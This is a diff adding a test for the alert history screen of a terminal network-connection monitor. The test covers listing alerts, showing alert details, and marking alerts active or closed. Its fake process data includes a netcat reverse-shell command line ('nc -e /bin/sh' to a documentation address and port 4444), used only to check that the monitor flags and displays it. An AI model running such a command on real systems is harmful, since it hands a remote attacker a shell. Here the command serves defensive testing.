@@ -470,3 +470,91 @@ def test_keyboard_navigation_over_many_pages():
             await settle(pilot, 2)
             assert table.cursor_row == 99 and cursor_visible()
     run(scenario())
+
+
+def test_alert_history_screen():
+    from wtfcalls_tui import AlertsScreen, TextModal
+
+    def inspector(pid):
+        return {'user': 'alice', 'exe': '/usr/bin/nc', 'cmdline': 'nc -e /bin/sh 203.0.113.9 4444',
+                'cwd': '/tmp', 'started': 1700000000.0, 'parent_pid': 4242, 'parent_name': 'bash'}
+
+    async def scenario():
+        app, collector, traffic = make_app([FIREFOX, NC])
+        app.tracker.security_monitor.process_inspector = inspector
+        app.tracker.security_monitor.threat_intel.known_malicious_ips.add("198.51.100.99")
+        traffic.counters[("192.168.1.10", 50003, "203.0.113.9", 4444)] = (2048, 512)
+
+        def alert_rows():
+            table = app.screen.query_one("#alerts_table")
+            return [[str(c) for c in table.get_row_at(i)] for i in range(table.row_count)]
+
+        async with app.run_test(size=(160, 40)) as pilot:
+            # Empty history
+            app.tracker.security_monitor.alert_history.clear()
+            app.tracker.security_monitor._open_alerts.clear()
+            collector.specs = [FIREFOX]
+            await settle(pilot)
+            assert "Alerts:" not in app.status_display.text
+            await pilot.press("a")
+            await pilot.pause()
+            assert isinstance(app.screen, AlertsScreen)
+            assert "none so far" in str(app.screen.query_one("#alerts_title").renderable)
+            await pilot.press("enter", "escape")
+            await pilot.pause()
+            assert app.is_running and not isinstance(app.screen, AlertsScreen)
+
+            # A suspicious and a malicious connection appear
+            collector.specs = [FIREFOX, NC,
+                               dict(pid=77, name="backup-agent", lp=50009, rip="198.51.100.99", rp=8443)]
+            await settle(pilot)
+            assert "Alerts: 2" in app.status_display.text
+
+            await pilot.press("a")
+            await pilot.pause()
+            rows = alert_rows()
+            assert sorted(r[1] for r in rows) == ["Malicious", "Suspicious"]
+            nc_row = next(r for r in rows if r[2] == "nc")
+            assert nc_row[3] == "30" and nc_row[4] == "203.0.113.9:4444"
+            assert nc_row[5] == "Suspicious port" and nc_row[7] == "active"
+
+            # Full context of one alert
+            await pilot.press(*(["down"] * rows.index(nc_row)), "enter")
+            await pilot.pause()
+            assert isinstance(app.screen, TextModal)
+            text = app.screen.text.plain
+            for expected in ("Suspicious (threat level 1)", "active: connection is still open",
+                             "Suspicious port: Connection to potentially suspicious port (level 1)",
+                             "nc (PID 30)", "alice", "/usr/bin/nc", "nc -e /bin/sh 203.0.113.9 4444",
+                             "/tmp", "bash (PID 4242)", "TCP", "outbound",
+                             "192.168.1.10 port 50003", "203.0.113.9 port 4444",
+                             "Received    512B", "Sent        2.0K"):
+                assert expected in text, expected
+            await pilot.press("escape")
+            await pilot.pause()
+            assert isinstance(app.screen, AlertsScreen)
+
+            # The connection closes: the alert stays in the history, marked closed.
+            # The open screen refreshes by itself.
+            collector.specs = [FIREFOX]
+            await settle(pilot)
+            app.screen.refresh_alerts()
+            await pilot.pause()
+            rows = alert_rows()
+            assert len(rows) == 2 and {r[7] for r in rows} == {"closed"}
+            assert "2 total, 0 active" in str(app.screen.query_one("#alerts_title").renderable)
+
+            # The same connection again is a new alert, not a duplicate of the open one
+            collector.specs = [FIREFOX, NC]
+            await settle(pilot, 3)
+            app.screen.refresh_alerts()
+            await pilot.pause()
+            rows = alert_rows()
+            assert len(rows) == 3 and [r[7] for r in rows].count("active") == 1
+            assert rows[0][2] == "nc" and rows[0][7] == "active"       # newest first
+
+            await pilot.press("a")                                     # a closes again
+            await pilot.pause()
+            assert not isinstance(app.screen, AlertsScreen)
+            assert "Alerts: 3" in app.status_display.text
+    run(scenario())
